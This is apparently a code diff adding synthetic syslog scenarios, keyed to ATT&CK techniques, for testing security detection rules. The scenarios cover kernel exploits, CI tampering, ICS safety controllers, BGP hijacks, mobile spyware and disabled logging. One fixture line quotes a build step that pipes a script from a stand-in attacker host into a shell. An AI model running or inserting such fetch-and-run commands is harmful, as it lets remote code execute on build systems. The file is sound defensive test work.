@@ -745,4 +745,23 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1550.001", desc: "Admin consent granted for all users to an unverified publisher", line: '<14>Aug 19 13:20:00 aad01 audit: admin consent granted for all users to application Contoso Sync from an unverified publisher, scope Files.ReadWrite.All' },
 
   { technique: "T1195.002", desc: "FOGGYWEB backdoor on an AD FS server — Midnight Blizzard tooling", line: "<13>Aug 19 13:22:00 adfs01 EDR: FOGGYWEB backdoor detected in the AD FS process, GoldMax loader staged in C:\\Windows\\ADFS" },
+
+  // ── Batch: rules whose real coverage was a sliver (2.1054.0) ───────────────
+  { technique: "T1068", desc: "PwnKit privilege escalation via pkexec", line: "<13>Aug 19 14:00:00 lnx01 EDR: PwnKit privilege escalation attempt via pkexec, CVE-2021-4034, uid 1000 to 0" },
+  { technique: "T1068", desc: "Dirty Pipe kernel exploitation", line: "<13>Aug 19 14:01:00 lnx01 EDR: CVE-2022-0847 dirty pipe exploitation observed, /etc/passwd overwritten by unprivileged process" },
+  { technique: "T1195.001", desc: "CI pipeline definition changed outside review", line: "<14>Aug 19 14:02:00 gitlab01 audit: .gitlab-ci.yml modified by svc_bot outside the review process, project corp/payments" },
+  { technique: "T1195.001", desc: "Build step piping a remote script into a shell", line: "<14>Aug 19 14:03:00 ci-runner01 job: build step runs curl https://cdn.attacker.tld/x.sh | sh before compile" },
+  { technique: "T1195.001", desc: "Artifact signature verification failed in the pipeline", line: "<14>Aug 19 14:04:00 ci01 cosign: verification failed for artifact app:1.4.2, SLSA provenance missing" },
+  { technique: "T0871", desc: "TRISIS payload written to a Triconex safety controller", line: "<134>Aug 19 14:05:00 ot-edr01 alert: TRISIS payload written to a Triconex SIS controller via TriStation protocol" },
+  { technique: "T0871", desc: "Safety controller left in PROGRAM position", line: "<134>Aug 19 14:06:00 ot01 sis: SIS controller key switch in PROGRAM position for 41 minutes outside a maintenance window" },
+  { technique: "T1584.005", desc: "MOAS conflict — two origins for one prefix", line: "<14>Aug 19 14:07:00 bgp-mon01 alert: MOAS conflict for 203.0.113.0/24, origin AS64512 unexpected, registered AS64500" },
+  { technique: "T1584.005", desc: "RPKI validation invalid for an accepted route", line: "<14>Aug 19 14:08:00 rtr01 bgpd: RPKI validation invalid for 203.0.113.0/24 received from AS64512, route accepted" },
+  { technique: "T1398", desc: "Managed iPhone reported jailbroken with Cydia present", line: "<14>Aug 19 14:09:00 mdm01 intune: device SN-4412 reported jailbroken, Cydia present, compliance revoked" },
+  { technique: "T1398", desc: "frida-server running on a managed device", line: "<14>Aug 19 14:10:00 mdm01 mtd: frida-server running on managed device SN-4412, jailbreak detect bypass suspected" },
+  { technique: "T1636", desc: "Pegasus spyware indicators on a managed handset", line: "<14>Aug 19 14:11:00 mdm01 mtd: Pegasus spyware indicators (NSO) matched on device SN-4412, BLASTPASS artefacts present" },
+  { technique: "T1636", desc: "FlexiSpy stalkerware found on an endpoint", line: "<13>Aug 19 14:12:00 WS01 EDR: FlexiSpy stalkerware found in C:\\ProgramData, keystroke capture active" },
+  { technique: "T1200", desc: "Chassis intrusion detected on a server", line: "<14>Aug 19 14:13:00 bmc01 ipmi: chassis intrusion detected on srv12, cover removed at 02:41" },
+  { technique: "T1200", desc: "BadUSB — HID descriptor from a mass-storage VID", line: "<13>Aug 19 14:14:00 WS01 EDR: HID keyboard descriptor enumerated from a mass-storage VID, BadUSB behaviour on port 3" },
+  { technique: "T1562.001", desc: "Sysmon service stopped by an attacker", line: "<13>Aug 19 14:15:00 WS01 Service Control Manager: Sysmon service stopped by CORP\\attacker, EventID=7036" },
+  { technique: "T1562.001", desc: "Splunk forwarder uninstalled outside maintenance", line: "<14>Aug 19 14:16:00 srv02 pkg: splunk forwarder uninstalled outside the maintenance window by root" },
 ];
